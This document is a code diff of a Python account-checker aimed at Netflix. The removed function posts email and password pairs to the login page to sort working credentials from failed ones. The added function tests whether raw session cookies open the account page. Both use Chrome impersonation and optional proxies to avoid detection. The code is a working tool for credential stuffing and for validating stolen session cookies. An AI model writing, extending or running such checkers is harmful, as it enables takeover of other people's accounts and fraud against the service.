@@ -1,15 +1,19 @@
 import os
-import re
 from urllib.parse import urlparse
 from curl_cffi.requests import AsyncSession
 
 PROXY_SERVER = os.environ.get("PROXY_SERVER", "").replace("[", "").replace("]", "").strip()
 PROXY_USERNAME = os.environ.get("PROXY_USERNAME", "").strip()
 PROXY_PASSWORD = os.environ.get("PROXY_PASSWORD", "").strip()
+USE_PROXY_FOR_COOKIE = os.environ.get("USE_PROXY_FOR_COOKIE", "false").strip().lower() in (
+    "1",
+    "true",
+    "yes",
+)
 
 
 def _build_proxy_url() -> str | None:
-    if not PROXY_SERVER:
+    if not USE_PROXY_FOR_COOKIE or not PROXY_SERVER:
         return None
     raw = PROXY_SERVER
 
@@ -37,25 +41,29 @@ def _build_proxy_url() -> str | None:
     return raw
 
 
-def _extract_hidden_inputs(html_text: str) -> dict[str, str]:
-    fields: dict[str, str] = {}
-    for match in re.finditer(r"<input\b[^>]*>", html_text, flags=re.IGNORECASE):
-        tag = match.group(0)
-        name_m = re.search(r'\bname=["\']([^"\']+)["\']', tag, flags=re.IGNORECASE)
-        if not name_m:
-            continue
-        type_m = re.search(r'\btype=["\']([^"\']+)["\']', tag, flags=re.IGNORECASE)
-        input_type = (type_m.group(1).lower() if type_m else "")
-        if input_type in ("hidden", ""):
-            val_m = re.search(r'\bvalue=["\']([^"\']*)["\']', tag, flags=re.IGNORECASE)
-            fields[name_m.group(1)] = val_m.group(1) if val_m else ""
-    return fields
+def _parse_cookie_header(cookie_str: str) -> dict[str, str]:
+    cookies: dict[str, str] = {}
+    cleaned = cookie_str.strip()
+    if cleaned.lower().startswith("cookie:"):
+        cleaned = cleaned.split(":", 1)[1].strip()
+    for part in cleaned.split(";"):
+        part = part.strip()
+        if "=" in part:
+            k, v = part.split("=", 1)
+            cookies[k.strip()] = v.strip()
+    return cookies
 
 
-async def check_netflix_credentials(email: str, password: str) -> tuple[bool, str]:
+async def check_cookie_valid(cookie_str: str) -> tuple[bool, str]:
+    if not cookie_str or not cookie_str.strip():
+        return False, "Missing cookie"
+
+    cookies_dict = _parse_cookie_header(cookie_str)
+    if not cookies_dict:
+        return False, "Invalid cookie format"
+
     proxy_url = _build_proxy_url()
     proxies = {"http": proxy_url, "https": proxy_url} if proxy_url else None
-    print(f"[validator] curl_cffi check for {email} | proxy={'yes' if proxies else 'no'}", flush=True)
 
     headers = {
         "User-Agent": (
@@ -70,76 +78,40 @@ async def check_netflix_credentials(email: str, password: str) -> tuple[bool, st
 
     try:
         async with AsyncSession(impersonate="chrome131", timeout=25) as session:
-            # Step 1: Load login page to establish session cookies & inspect response
-            get_resp = await session.get(
-                "https://www.netflix.com/login",
+            resp = await session.get(
+                "https://www.netflix.com/youraccount",
+                cookies=cookies_dict,
                 headers=headers,
                 proxies=proxies,
                 allow_redirects=True,
             )
-            html_body = get_resp.text or ""
-            lower_body = " ".join(html_body.lower().split())
+            final_url = str(resp.url).lower()
+            body = " ".join((resp.text or "").lower().split())
+
             print(
-                f"[validator] GET status={get_resp.status_code} url={get_resp.url} len={len(html_body)}",
+                f"[cookie-check] status={resp.status_code} url={final_url} len={len(resp.text or '')}",
                 flush=True,
             )
 
-            if "something went wrong" in lower_body:
-                return False, f"Transient HTTP block/error on {get_resp.url} (status={get_resp.status_code})"
+            # If redirected to login or sign-in page, cookie is not valid/active
+            if "/login" in final_url or "sign in" in body[:4000] and "membership" not in body:
+                return False, f"Cookie expired or redirected to login ({final_url})"
 
-            # Step 2: Build payload from any hidden inputs + email/password
-            payload = _extract_hidden_inputs(html_body)
-            payload["userLoginId"] = email
-            payload["password"] = password
-
-            post_headers = {
-                **headers,
-                "Content-Type": "application/x-www-form-urlencoded",
-                "Origin": "https://www.netflix.com",
-                "Referer": str(get_resp.url),
-            }
-
-            post_resp = await session.post(
-                str(get_resp.url),
-                data=payload,
-                headers=post_headers,
-                proxies=proxies,
-                allow_redirects=True,
-            )
-            post_html = post_resp.text or ""
-            post_lower = " ".join(post_html.lower().split())
-            post_url = str(post_resp.url).lower()
-
-            print(
-                f"[validator] POST status={post_resp.status_code} url={post_url} len={len(post_html)}",
-                flush=True,
-            )
-
-            invalid_markers = [
-                "incorrect password",
-                "wrong password",
-                "sorry, we can't find an account",
-                "can't find an account with this email",
-                "no account found with this email",
-                "doesn't match our records",
-            ]
-            if any(m in post_lower for m in invalid_markers):
-                return False, f"Invalid credentials ({post_resp.status_code})"
-
-            success_markers = [
-                "/browse",
-                "/youraccount",
-                "/profiles",
+            # Authenticated account/browse indicators
+            auth_markers = [
+                "membership & billing",
+                "account",
+                "profiles",
                 "who's watching?",
                 "manage profiles",
-                "sign-in code",
-                "verification code",
+                "plan details",
+                "sign out of all devices",
             ]
-            if any(m in post_url or m in post_lower for m in success_markers):
-                return True, f"Authenticated / code flow ({post_url})"
+            if resp.status_code == 200 and any(m in body for m in auth_markers):
+                return True, f"Valid cookie session ({final_url})"
 
-            return False, f"Unclear HTTP response status={post_resp.status_code} url={post_url}"
+            return False, f"Unclear cookie response status={resp.status_code} url={final_url}"
 
     except Exception as exc:
-        print(f"[validator] curl_cffi error: {type(exc).__name__}: {exc}", flush=True)
-        return False, f"HTTP error: {type(exc).__name__}: {exc}"
+        print(f"[cookie-check] error: {type(exc).__name__}: {exc}", flush=True)
+        return False, f"Cookie check error: {type(exc).__name__}: {exc}"
